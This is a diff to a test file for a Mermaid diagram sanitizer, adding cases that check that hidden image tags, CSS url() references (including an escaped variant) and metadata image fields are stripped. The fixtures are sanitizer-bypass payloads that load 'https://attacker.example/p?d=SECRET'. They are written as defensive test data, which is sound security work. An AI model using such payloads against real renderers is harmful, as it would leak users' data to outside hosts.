@@ -30,6 +30,7 @@ const sanitize = (
 };
 
 const LABEL_REGEX = /label: ?"hi"/;
+const TAG_WITH_ATTACKER_REGEX = /<[^<]*attacker/;
 const ATTACKER = "https://attacker.example/p?d=SECRET";
 
 describe("sanitizeMermaidSource", () => {
@@ -132,6 +133,73 @@ describe("sanitizeMermaidSource", () => {
       );
     });
 
+    it.each([
+      ["a comment", `flowchart TD\n  %% <x a='\n  A["<img src=${ATTACKER}>'"]`],
+      [
+        "an earlier label",
+        `flowchart TD\n  A["<x a='"] --> B["<img src=${ATTACKER}>'"]`,
+      ],
+      [
+        "an earlier label with a disallowed style",
+        `flowchart TD\n  A["<x style='background:url(${ATTACKER}/s)' a='"] --> B["<img src=${ATTACKER}>'"]`,
+      ],
+      [
+        "an unfinished tag",
+        `flowchart TD\n  A["<x"] --> B["<img src=${ATTACKER}>"]`,
+      ],
+      [
+        "a double-quoted value",
+        `flowchart TD\n  A[<x a="] --> B["<img src=${ATTACKER}>"]`,
+      ],
+    ])("does not let a quote in %s hide a later tag", (_name, source) => {
+      const result = sanitize(source);
+      // The earlier tag is left as inert text (`#lt;`), the image is removed
+      expect(result).not.toMatch(TAG_WITH_ATTACKER_REGEX);
+      expect(result).not.toContain("<img");
+      expect(result).toContain("Image blocked");
+    });
+
+    it("drops comment lines like Mermaid does", () => {
+      expect(
+        sanitize("flowchart TD\n  %% a comment\n  A --> B\n%%{init: {}}%%")
+      ).toBe("flowchart TD\n  A --> B\n%%{init: {}}%%");
+    });
+
+    it.each([
+      ["mask", "mask"],
+      ["filter", "filter"],
+      ["clip-path", "clip-path"],
+      ["fill", "fill"],
+      ["stroke", "stroke"],
+      ["marker-end", "marker-end"],
+      ["cursor", "cursor"],
+      ["escaped", "mask"],
+    ])("removes a disallowed url() in a %s attribute", (name, attribute) => {
+      const url =
+        name === "escaped" ? `\\75 rl(${ATTACKER})` : `url(${ATTACKER})`;
+      const result = sanitize(
+        `flowchart TD\n  A["<svg><rect ${attribute}='${url}'/></svg>"] --> B`
+      );
+      expect(result).not.toContain("attacker.example");
+      expect(result).toContain("<rect");
+    });
+
+    it("keeps local url(#id) in presentation attributes", () => {
+      const source = `A["<svg><rect mask='url(#m)' fill='url(#g)' stroke='red'/></svg>"]`;
+      expect(sanitize(source)).toBe(source);
+    });
+
+    it("escapes & in a rewritten URL", () => {
+      const result = sanitize(
+        `A["<img src='https://cdn.example.com/a.png'>"]`,
+        RESTRICTED,
+        (url) => `https://proxy.example/?u=${encodeURIComponent(url)}&w=100`
+      );
+      expect(result).toBe(
+        `A["<img src='https://proxy.example/?u=https%3A%2F%2Fcdn.example.com%2Fa.png&amp;w=100'>"]`
+      );
+    });
+
     it("resolves relative URLs against defaultOrigin", () => {
       const options = {
         ...RESTRICTED,
@@ -223,6 +291,24 @@ describe("sanitizeMermaidSource", () => {
       ]) {
         expect(sanitize(`A@{ ${metadata} }`)).not.toContain("attacker");
       }
+    });
+
+    it.each([
+      ["a comment", `%% @{ "\nflowchart TD\n  A@{ img: "${ATTACKER}" }`],
+      [
+        "an unclosed block",
+        `flowchart TD\n  X@{ label: "oops\n  A@{ img: "${ATTACKER}" }`,
+      ],
+      [
+        "an unclosed block without quotes",
+        `flowchart TD\n  X@{\n  A@{ img: "${ATTACKER}" }`,
+      ],
+      [
+        "an unclosed comment block",
+        `flowchart TD\n  %% X@{ "\n  A@{ img: "${ATTACKER}", label: "hi" }`,
+      ],
+    ])("does not let %s hide a later image", (_name, source) => {
+      expect(sanitize(source)).not.toContain("attacker");
     });
 
     it("leaves ordinary shapes alone", () => {
